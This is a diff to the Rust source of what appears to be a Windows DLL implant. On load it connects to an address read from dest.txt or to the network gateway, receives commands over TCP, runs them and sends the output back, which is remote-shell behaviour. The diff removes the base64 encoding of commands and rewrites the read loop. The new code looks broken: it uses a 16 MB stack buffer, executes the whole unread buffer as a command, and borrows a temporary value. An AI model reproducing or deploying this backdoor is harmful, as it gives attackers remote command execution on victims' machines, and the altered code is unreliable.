@@ -11,7 +11,6 @@ use std::net::{TcpStream, ToSocketAddrs};
 use std::thread;
 use std::time::Duration;
 
-use base64::{Engine as _, engine::general_purpose};
 use windows_sys::Win32::Foundation::HINSTANCE;
 use windows_sys::Win32::System::LibraryLoader::DisableThreadLibraryCalls;
 use windows_sys::Win32::System::SystemServices::DLL_PROCESS_ATTACH;
@@ -41,7 +40,7 @@ fn get_gateway() -> Option<String> {
     None
 }
 
-fn run_command(cmd: &str) -> String {
+fn run_and_reply_command(cmd: String) -> String {
     let tmp_dir = ".\\tmp";
     let _ = fs::create_dir_all(tmp_dir);
 
@@ -61,10 +60,13 @@ fn run_command(cmd: &str) -> String {
 
 fn bridge_session() {
     // Read destination
-    let dest = read_file("dest.txt")
-        .map(|s| s.trim().to_string())
-        .or_else(get_gateway)
-        .unwrap_or_else(|| "127.0.0.1".to_string());
+    let dest = {
+        let contents = read_file("dest.txt");
+        contents
+            .map(|s| s.trim().to_string())
+            .or_else(get_gateway)
+            .unwrap_or_else(|| "127.0.0.1".to_string())
+    };
 
     println!("CONNECTING TO ADDRESS: {}", dest);
 
@@ -98,43 +100,15 @@ fn bridge_session() {
     }
 
     // Serve commands
-    let mut line_buf = String::new();
-    let mut byte = [0u8; 1];
+    let mut line_buf = Vec::<u8>::new();
+    let mut cmd = [0u8; 0x1000000];
     loop {
         line_buf.clear();
-        // Read one line
-        loop {
-            match stream.read(&mut byte) {
-                Ok(1) => {
-                    if byte[0] == b'\n' {
-                        break;
-                    }
-                    if byte[0] != b'\r' {
-                        line_buf.push(byte[0] as char);
-                    }
-                }
-                _ => return, // EOF or error
-            }
-        }
+        stream.read(&mut cmd);
+        let cmd_str = String::from_utf8_lossy(&cmd).into_owned();
 
-        if line_buf.is_empty() {
-            continue;
-        }
-
-        let cmd = general_purpose::STANDARD
-            .decode(&line_buf)
-            .unwrap_or_default();
-        if cmd.is_empty() {
-            continue;
-        }
-        let cmd_str = String::from_utf8_lossy(&cmd);
-
-        let output = run_command(&cmd_str);
-        let encoded = general_purpose::STANDARD.encode(output.as_bytes());
-        let mut reply = encoded;
-        reply.push('\n');
-
-        if !send_all(&mut stream, reply.as_bytes()) {
+        let reply = run_and_reply_command(cmd_str).as_bytes();
+        if !send_all(&mut stream, reply) {
             return;
         }
     }
